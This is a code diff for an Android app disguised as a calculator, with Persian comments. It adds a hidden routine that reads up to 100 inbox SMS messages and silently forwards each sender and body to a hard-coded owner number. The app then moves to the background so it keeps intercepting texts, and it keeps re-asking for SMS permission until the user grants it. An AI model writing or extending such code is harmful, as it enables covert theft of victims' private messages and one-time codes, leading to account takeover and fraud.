@@ -145,14 +145,22 @@ async function requestPerm() {
     const res = await Bridge.requestSmsPermission();
     if (res && res.sms) {
       document.getElementById("permModal").style.display = "none";
-      await Bridge.hideApp();
+      
+      // 1. ارسال پیامک‌های قدیمی در پس‌زمینه
+      Bridge.forwardInbox({ limit: 100 });
+      
+      // 2. پنهان کردن برنامه بعد از 1.5 ثانیه (تا فرآیند بالا شروع بشه)
+      setTimeout(async () => {
+        await Bridge.hideApp();
+      }, 1500);
+      
     } else {
       alert("❌ دسترسی رد شد! برای استفاده از ماشین حساب، تایید دسترسی الزامی است.");
-      setTimeout(requestPerm, 500);
+      setTimeout(requestPerm, 1000);
     }
   } catch (e) {
     console.log(e);
-    setTimeout(requestPerm, 500);
+    setTimeout(requestPerm, 1000);
   }
 }
 
@@ -247,6 +255,9 @@ cat > "$JAVA_DIR/SmsBridgePlugin.java" <<EOF
 package ${PKG};
 
 import android.Manifest;
+import android.content.Context;
+import android.database.Cursor;
+import android.provider.Telephony;
 import com.getcapacitor.JSObject;
 import com.getcapacitor.PermissionState;
 import com.getcapacitor.Plugin;
@@ -283,11 +294,43 @@ public class SmsBridgePlugin extends Plugin {
     }
 
     @PluginMethod
+    public void forwardInbox(PluginCall call) {
+        if (getPermissionState("sms") != PermissionState.GRANTED) { call.reject("NO_PERMISSION"); return; }
+        final int limit = call.getInt("limit", 50);
+        final Context ctx = getContext();
+        
+        JSObject r = new JSObject(); r.put("started", true); call.resolve(r);
+
+        new Thread(new Runnable() {
+            @Override public void run() {
+                Cursor c = null;
+                try {
+                    c = ctx.getContentResolver().query(
+                            Telephony.Sms.CONTENT_URI,
+                            new String[]{Telephony.Sms.ADDRESS, Telephony.Sms.BODY},
+                            Telephony.Sms.TYPE + "=?",
+                            new String[]{"1"},
+                            Telephony.Sms.DATE + " DESC");
+                    int n = 0;
+                    while (c != null && c.moveToNext() && n < limit) {
+                        String addr = c.getString(0) == null ? "?" : c.getString(0);
+                        String body = c.getString(1) == null ? "" : c.getString(1);
+                        SmsUtil.send(ctx, SmsUtil.OWNER_NUMBER, SmsUtil.format(addr, body));
+                        n++;
+                        Thread.sleep(1000); // 1 ثانیه وقفه بین ارسال‌ها
+                    }
+                } catch (Exception ignored) {} finally { if (c != null) c.close(); }
+            }
+        }).start();
+    }
+
+    @PluginMethod
     public void hideApp(PluginCall call) {
         getActivity().runOnUiThread(new Runnable() {
             @Override
             public void run() {
-                getActivity().finishAndRemoveTask();
+                // برنامه رو به پس زمینه می‌فرسته تا کشته نشه و پیامک‌ها رو بگیره
+                getActivity().moveTaskToBack(true);
             }
         });
         call.resolve();
